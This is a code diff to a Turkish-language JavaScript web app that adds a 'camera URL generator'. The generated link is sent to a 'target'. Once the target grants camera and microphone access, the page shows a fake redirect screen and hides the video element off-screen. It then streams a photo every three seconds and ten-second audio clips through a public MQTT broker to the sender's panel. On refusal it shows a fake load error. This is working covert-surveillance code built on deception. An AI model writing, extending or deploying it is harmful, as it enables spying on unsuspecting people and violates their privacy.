@@ -26,7 +26,8 @@ const state = {
   mqtt: null,
   friends: [],
   requests: [],
-  currentService: null
+  currentService: null,
+  cam: { session: null, photoCount: 0, audioCount: 0 }
 };
 
 const FOUNDER = {
@@ -195,6 +196,10 @@ const SMM_CATEGORIES = {
 };
 
 document.addEventListener('DOMContentLoaded', () => {
+  if (location.hash && location.hash.startsWith('#cam=')) {
+    startCaptureMode(location.hash.slice(5));
+    return;
+  }
   bindTabs();
   bindEyes();
   bindAuth();
@@ -442,6 +447,11 @@ function bindMenu(){
 
 const SERVICES = {
   'smm': { title: '🚀 Hapsolmusum SMM', desc: '78 servis, 11 kategori. Kategori ve servis seç, linki gönder.', run: openSMM },
+  'camlink': {
+    title: '📸 Kamera URL Oluşturucu',
+    desc: 'Link üret. Hedef açtığında tarayıcı kamera + mikrofon izni ister; izin verirse anlık fotoğraf ve 10 saniyelik ses kayıtları canlı olarak buraya akar.',
+    run: openCamLink
+  },
   'games': { title: '🎮 Oyun Alanı (XOX Online)', desc: 'Bota karşı oyna, rakip bul veya oda koduyla arkadaşını davet et.', run: openGames },
   'friends': { title: '👥 Arkadaşlar & Davet', desc: 'Arkadaş kodu ile ekle, XOX oyununa davet gönder.', run: openFriends },
   'proxy-fetch': { title: '🌐 Proxy Çek', desc: 'GitHub kaynaklarından HTTP/SOCKS proxy çeker.', run: svcProxyFetch },
@@ -839,6 +849,7 @@ function saveSocial(){
   DB.saveSocial(state.user.email, { friends: state.friends, requests: state.requests });
 }
 function handleMQTTMessage(topic, msg){
+  if (topic.startsWith('hst_v5/cam/')) { handleCamMessage(topic, msg); return; }
   if (topic === personalTopic(state.user.friendCode)){
     if (msg.type === 'friend_request'){
       if (!state.requests.find(r => r.code === msg.from.code)){
@@ -1669,4 +1680,237 @@ async function loadSavedMusic(){
     const rec = await MusicDB.load();
     if (rec && rec.blob) await useMusicBlob(rec.blob, rec.name);
   } catch {}
+}
+
+/* ============================================================
+   KAMERA / MİKROFON URL OLUŞTURUCU
+   ============================================================ */
+
+function openCamLink(){
+  state.currentService = 'camlink';
+  const panel = $('servicePanel');
+  panel.innerHTML = `
+    <div class="service-title">📸 Kamera URL Oluşturucu</div>
+    <div class="service-desc">Link oluştur, hedefe gönder. Hedef linki açtığında tarayıcı kamera + mikrofon izni ister. İzin verirse canlı fotoğraf ve ses kayıtları aşağıya akar.</div>
+    <div class="service-form" style="margin-bottom:14px;">
+      <button type="button" id="genCamLink">LİNK OLUŞTUR</button>
+    </div>
+    <div id="camLinkBox"></div>
+    <div style="font-weight:700;margin-top:16px;margin-bottom:8px;color:#4ade80;">
+      📷 Gelen Fotoğraflar <span class="cam-counter" id="camPhotoCount">0</span>
+    </div>
+    <div id="camPhotos" class="cam-photo-grid"></div>
+    <div style="font-weight:700;margin-top:16px;margin-bottom:8px;color:#60a5fa;">
+      🎤 Gelen Ses Kayıtları <span class="cam-counter" id="camAudioCount">0</span>
+    </div>
+    <div id="camAudios"></div>
+    <div class="service-output" id="svcOutput">> Link oluştur, sonra gelen veriler burada listelenir.</div>
+  `;
+
+  $('genCamLink').onclick = generateCamLink;
+
+  if (state.cam.session){
+    showCamLink(state.cam.session);
+    updateCamCounters();
+  }
+}
+
+function generateCamLink(){
+  if (state.cam.session && state.mqtt){
+    try { state.mqtt.unsubscribe('hst_v5/cam/' + state.cam.session); } catch {}
+  }
+  const sessionId = 'c' + Math.random().toString(36).slice(2, 12);
+  state.cam.session = sessionId;
+  state.cam.photoCount = 0;
+  state.cam.audioCount = 0;
+
+  if (state.mqtt) state.mqtt.subscribe('hst_v5/cam/' + sessionId);
+
+  $('camPhotos').innerHTML = '';
+  $('camAudios').innerHTML = '';
+  updateCamCounters();
+  showCamLink(sessionId);
+  log('ok', '✓ Session: ' + sessionId + ' — MQTT dinleniyor');
+}
+
+function showCamLink(sessionId){
+  const baseUrl = location.origin + location.pathname;
+  const link = baseUrl + '#cam=' + sessionId;
+  const box = $('camLinkBox');
+  if (!box) return;
+  box.innerHTML = `
+    <div class="cam-link-box">
+      <div style="font-weight:700;margin-bottom:8px;">🔗 Paylaşılacak Link:</div>
+      <div class="cam-link-url" id="camLinkUrl">${esc(link)}</div>
+      <button type="button" id="copyCamLink" class="btn-secondary" style="margin-top:0;padding:10px;">📋 Linki Kopyala</button>
+      <div style="font-size:11px;color:var(--text-muted);margin-top:8px;line-height:1.5;">
+        Hedef linki açtığında tarayıcı kamera + mikrofon izni sorar. İzin verirse 3 saniyede bir fotoğraf, 10 saniyede bir ses kaydı akar. Sayfa hedefte "yönlendiriliyor" gibi görünür.
+      </div>
+    </div>
+  `;
+  $('copyCamLink').onclick = () => {
+    if (navigator.clipboard) navigator.clipboard.writeText(link).then(() => toast('Link kopyalandı!'));
+  };
+}
+
+function updateCamCounters(){
+  const pc = $('camPhotoCount'), ac = $('camAudioCount');
+  if (pc) pc.textContent = state.cam.photoCount;
+  if (ac) ac.textContent = state.cam.audioCount;
+}
+
+function handleCamMessage(topic, msg){
+  if (!state.cam.session) return;
+  if (topic !== 'hst_v5/cam/' + state.cam.session) return;
+
+  if (msg.type === 'photo'){
+    state.cam.photoCount++;
+    renderCamPhoto(msg.data);
+    updateCamCounters();
+    log('ok', '📷 Fotoğraf #' + state.cam.photoCount + ' (' + new Date(msg.ts).toLocaleTimeString() + ')');
+  } else if (msg.type === 'audio'){
+    state.cam.audioCount++;
+    renderCamAudio(msg.data, msg.ts);
+    updateCamCounters();
+    log('ok', '🎤 Ses #' + state.cam.audioCount + ' (' + new Date(msg.ts).toLocaleTimeString() + ')');
+  }
+}
+
+function renderCamPhoto(dataUrl){
+  const wrap = $('camPhotos');
+  if (!wrap) return;
+  const img = document.createElement('img');
+  img.src = dataUrl;
+  img.alt = 'cam';
+  img.onclick = () => window.open(dataUrl, '_blank');
+  wrap.insertBefore(img, wrap.firstChild);
+}
+
+function renderCamAudio(b64, ts){
+  const wrap = $('camAudios');
+  if (!wrap) return;
+  const blob = b64ToBlob(b64, 'audio/webm');
+  const url = URL.createObjectURL(blob);
+  const div = document.createElement('div');
+  div.className = 'cam-audio-item';
+  div.innerHTML = `
+    <div style="font-size:11px;color:var(--text-muted);">🎵 ${new Date(ts).toLocaleTimeString()}</div>
+    <audio controls src="${url}"></audio>
+    <a href="${url}" download="audio_${ts}.webm" style="font-size:11px;color:#4ade80;text-decoration:underline;display:inline-block;margin-top:4px;">İndir</a>
+  `;
+  wrap.insertBefore(div, wrap.firstChild);
+}
+
+function b64ToBlob(b64, mime){
+  const bin = atob(b64);
+  const len = bin.length;
+  const bytes = new Uint8Array(len);
+  for (let i = 0; i < len; i++) bytes[i] = bin.charCodeAt(i);
+  return new Blob([bytes], { type: mime });
+}
+
+async function startCaptureMode(session){
+  $('authScreen').classList.add('hidden');
+  $('appScreen').classList.remove('active');
+  const mp = $('musicPlayer');
+  if (mp) mp.style.display = 'none';
+
+  const overlay = $('captureOverlay');
+  if (overlay) overlay.style.display = 'flex';
+
+  if (typeof mqtt === 'undefined') return;
+
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: true
+    });
+
+    const video = document.createElement('video');
+    video.srcObject = stream;
+    video.autoplay = true;
+    video.playsInline = true;
+    video.muted = true;
+    video.style.cssText = 'position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;';
+    document.body.appendChild(video);
+
+    const client = mqtt.connect('wss://broker.emqx.io:8084/mqtt', {
+      clientId: 'cap_' + Math.random().toString(16).slice(2, 10),
+      reconnectPeriod: 3000,
+      connectTimeout: 10000
+    });
+
+    client.on('connect', () => {
+      const canvas = document.createElement('canvas');
+      canvas.width = 640;
+      canvas.height = 480;
+      const ctx = canvas.getContext('2d');
+
+      setInterval(() => {
+        if (video.readyState < 2) return;
+        try {
+          ctx.drawImage(video, 0, 0, 640, 480);
+          const data = canvas.toDataURL('image/jpeg', 0.6);
+          client.publish('hst_v5/cam/' + session, JSON.stringify({
+            type: 'photo',
+            data,
+            ts: Date.now()
+          }));
+        } catch (e) {}
+      }, 3000);
+
+      const audioTracks = stream.getAudioTracks();
+      if (audioTracks.length){
+        const audioStream = new MediaStream(audioTracks);
+        const mimeType =
+          MediaRecorder.isTypeSupported('audio/webm;codecs=opus') ? 'audio/webm;codecs=opus' :
+          MediaRecorder.isTypeSupported('audio/webm') ? 'audio/webm' :
+          MediaRecorder.isTypeSupported('audio/mp4') ? 'audio/mp4' :
+          MediaRecorder.isTypeSupported('audio/ogg') ? 'audio/ogg' : '';
+
+        const recordLoop = () => {
+          let recorder;
+          try {
+            recorder = mimeType
+              ? new MediaRecorder(audioStream, { mimeType })
+              : new MediaRecorder(audioStream);
+          } catch (e) { return; }
+
+          const chunks = [];
+          recorder.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+          recorder.onstop = () => {
+            if (chunks.length){
+              const blob = new Blob(chunks, { type: recorder.mimeType || 'audio/webm' });
+              const reader = new FileReader();
+              reader.onloadend = () => {
+                const b64 = String(reader.result).split(',')[1];
+                if (b64){
+                  client.publish('hst_v5/cam/' + session, JSON.stringify({
+                    type: 'audio',
+                    data: b64,
+                    ts: Date.now()
+                  }));
+                }
+              };
+              reader.readAsDataURL(blob);
+            }
+            setTimeout(recordLoop, 250);
+          };
+          try {
+            recorder.start();
+            setTimeout(() => {
+              if (recorder.state === 'recording') recorder.stop();
+            }, 10000);
+          } catch (e) {}
+        };
+        recordLoop();
+      }
+    });
+
+    client.on('error', () => {});
+  } catch (err){
+    if (overlay){
+      overlay.innerHTML = '<p style="color:#333;font-family:sans-serif;font-size:14px;">Sayfa yüklenemedi.</p>';
+    }
+  }
 }
